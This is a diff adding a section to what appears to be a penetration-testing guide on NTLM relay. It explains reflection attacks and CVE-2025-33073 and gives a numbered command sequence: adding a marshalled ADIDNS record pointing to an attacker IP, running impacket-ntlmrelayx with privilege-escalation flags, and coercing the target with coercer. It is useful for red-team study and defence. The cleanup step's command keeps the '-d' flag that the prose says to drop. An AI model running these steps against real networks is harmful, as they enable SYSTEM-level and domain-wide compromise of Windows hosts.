@@ -181,6 +181,102 @@ Vulnerable versions:
 - **Windows Server 2016**
 - **Windows Server 2019** (before June 2019 patches)
 
+### Reflection
+
+**Reflection** is a special case of NTLM relay in which the victim and the target are **the same machine**. You force a host to authenticate to you, then send that authentication straight back to it, so it ends up logging itself in on your behalf.
+
+```
+DC01 --(coerced authentication)--> Attacker --(same authentication)--> DC01
+```
+
+Reflection has been blocked since MS08-068 and later fixes, but bypasses such as CVE-2025-33073 reopen it by making Windows mishandle the check for "is this authentication my own?".
+
+**Why it matters**:
+
+- **High privilege:** the reflected session can carry SYSTEM-level rights on that host, well beyond what a relayed machine account normally gets.
+- **Low entry bar:** an ordinary domain user can be enough to create the DNS record and trigger coercion.
+- **No second target needed:** one vulnerable host can be compromised on its own, so "our machine accounts have no rights elsewhere" is no defence.
+- **Domain impact:** if the host is a DC, this can mean compromise of the whole domain.
+
+#### CVE-2025-33073
+
+CVE-2025-33073 is a **flaw in how the Windows SMB client identifies who it is talking to**.
+
+Windows accepts a special form of host name that carries extra encoded ("marshalled") information about the target. Different components read that name differently:
+
+- **Network resolution** treats the whole string as the host name, so it can point to any machine.
+- **Authentication** strips the encoded part and sees only the remaining name, which can be the local machine.
+
+Take a server called `SRV1` and this name:
+
+```
+localhost + 1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA (encoded extra information)
+```
+
+| Component          | What it reads                          | What it concludes                                    |
+| ------------------ | -------------------------------------- | ---------------------------------------------------- |
+| Network resolution | `SRV11UWhRC...` (the whole string)     | "This is another host, at the address DNS gives me." |
+| Authentication     | `localhost` (the encoded part removed) | "The target is `localhost`. That's me."              |
+
+Because of this mismatch, Windows can be connected to a remote system while believing it is **authenticating to itself**. It then applies **local authentication**, which grants a highly privileged (SYSTEM) context. The safeguards meant to stop a machine's authentication being reflected back to it don't catch this case.
+
+**Prerequisites:**
+
+- The target is missing the June 2025 patch.
+- For SMB to SMB  - The target should not enforce SMB signing. This usually rules out DCs.
+- You have valid domain credentials.
+- You can create an ADIDNS record (authenticated users can by default).
+
+1 - Check the target:
+
+```shell
+nxc smb <TARGET_IP> -u <USER> -p '<PASS>' -d <DOMAIN> -M ntlm_reflection
+```
+
+2 - Add the marshalled DNS record, pointing to your host using `dnstool.py` from [krbrelayx](https://github.com/dirkjanm/krbrelayx/tree/master):
+
+```shell
+python3 dnstool.py -u '<DOMAIN>\<USER>' -p '<PASS>' -a add -r 'localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA' -d <ATTACKER_IP> <DC_IP>
+```
+
+3 - Verify that it resolves before continuing. Replication into DNS can take a few minutes:
+
+```shell
+dig +short localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA.<DOMAIN> @<DC_IP>
+```
+
+4 - Start the relay, targeting the same machine you will coerce, for example:
+
+```shell
+# Requires signing disabled on the target
+impacket-ntlmrelayx -t smb://<TARGET_IP> -smb2support
+
+# SMB to LDAP with target vulnerable to Drop-the-mic
+impacket-ntlmrelayx -t ldaps://<TARGET_IP> -smb2support --remove-mic --escalate-user <YOUR_USER> --no-validate-privs
+```
+
+5 - Coerce the target, using the record name as the listener:
+
+```shell
+coercer coerce -u <USER> -p '<PASS>' -d <DOMAIN> \
+  -t <TARGET_IP> \
+  -l localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA
+```
+
+6 - Clean up:
+
+Run the `dnstool.py` command again with `-a remove` and without `-d`.
+
+```shell
+python3 dnstool.py -u '<DOMAIN>\<USER>' -p '<PASS>' -a remove -r 'localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA' -d <ATTACKER_IP> <DC_IP>
+```
+
+This may only tombstone the record instead of complete removal.
+
+When relaying SMB to LDAP(s), if the target is mitigated against Drop-the-mic (CVE-2019-1040), in order for the attack to work, it's necessary to use the following [impacket fork](https://github.com/decoder-it/impacket-partial-mic)'s `ntlmrelayx` script, which implements the flag `--remove-mic-partial`:
+
+- With this flag, `ntlmrelayx` strips the sign/seal flags but keeps the MIC. This will work only for local authentication i.e. when relaying reflectively and not against other hosts.
+
 ### Mitigations
 
 - **SMB and LDAP Session Signing**    
